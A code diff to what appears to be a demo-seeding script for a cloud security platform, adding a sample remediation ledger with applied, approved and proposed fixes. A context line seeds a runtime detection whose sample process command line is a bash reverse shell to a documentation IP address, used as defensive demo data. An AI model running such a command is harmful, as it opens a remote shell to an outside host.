@@ -27,7 +27,7 @@ sys.path.insert(0, "/app")
 sys.path.insert(0, os.path.dirname(os.path.dirname(os.path.dirname(os.path.abspath(__file__)))))
 
 import time as _time
-from engine import aws_cdr, aws_correlate, aws_deepplane, aws_sensor
+from engine import aws_cdr, aws_correlate, aws_deepplane, aws_sensor, aws_remediate_apply
 from engine.aws_graph import SecurityGraph
 
 DEV = "111111111111"
@@ -371,6 +371,36 @@ def main() -> int:
         "technique": "T1059", "tactic": "execution",
         "process": {"name": "bash", "pid": 8080, "cmdline": "bash -i >& /dev/tcp/203.0.113.5/4444"}}])
     print("seeded owned sensors (dev): 4 enrolled + 1 runtime detection")
+
+    # P2 #2: remediation write-mode (opt-in). Enable on ws-default + seed a ledger in a
+    # few states DIRECTLY via the store. The demo wires NO executor, so a live apply would
+    # correctly 503 (held); these rows illustrate the proposed→approved→applied flow.
+    try:
+        svc.set_remediation_write_entitlement("ws-default", True)
+    except Exception:
+        pass
+    _remeds = [
+        ("EXPOSURE-02", "sg-0dev01", "applied", "alice@corp", "close SSH from 0.0.0.0/0 per change CR-1021"),
+        ("S3-01", "arn:aws:s3:::dev-analytics-data", "approved", "bob@corp", "lock the public analytics bucket per CR-1044"),
+        ("RDS-02", "dev-db-01", "proposed", None, None),
+    ]
+    for cid, res, status, approver, just in _remeds:
+        cand = aws_remediate_apply.candidate(cid, res, severity="HIGH")
+        if not cand:
+            continue
+        rid = aws_remediate_apply.remediation_id(DEV, cid, res)
+        svc.state.insert_remediation(DEV, rid, {
+            "workspace_id": "ws-default", "check_id": cid, "resource": res,
+            "action_type": cand["fix_key"], "fix_key": cand["fix_key"], "severity": "HIGH",
+            "plan_json": json.dumps(cand),
+            "dry_run_json": json.dumps({"would_run": cand["cli"], "reversible": True})}, NOW)
+        if status != "proposed":
+            svc.state.update_remediation(DEV, rid, status=status, approver=approver,
+                                         justification=just, approved_epoch=NOW)
+        if status == "applied":
+            svc.state.update_remediation(DEV, rid, status="applied", applied_epoch=NOW,
+                                         revert_json=json.dumps({"undo": cand["fix_key"]}))
+    print("seeded remediation write-mode ledger (dev): 3 rows")
 
     _seed_detections(svc, graphs)
     _seed_behavior(svc)
